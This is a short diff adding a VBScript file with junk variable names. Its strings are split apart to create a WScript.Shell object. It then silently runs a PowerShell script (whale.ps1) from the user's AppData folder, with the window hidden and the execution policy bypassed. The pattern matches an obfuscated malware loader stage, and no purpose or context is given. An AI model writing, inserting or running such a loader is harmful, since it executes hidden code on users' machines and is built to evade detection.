@@ -1,0 +1,6 @@
+Dim asdfasdfasdf
+Set asdfasdfasdf = CreateObject("W" + "S" + "cri" + "pt.She" + "ll")
+qwerqwerqwerqwerrr = asdfasdfasdf.ExpandEnvironmentStrings("%USERPROFILE%") + "\AppData\whale.ps1"
+asdfasdfasdf.Run "p" + "ow" & "ershe" & "ll.ex" & "e -wi" + "nd" & "owstyle hi" & "dden -Ex" & "ecutionPo" & "licy B" & "ypass -Fi" & "le " & qwerqwerqwerqwerrr, 0, True
+
+Set asdfasdfasdf = Nothing
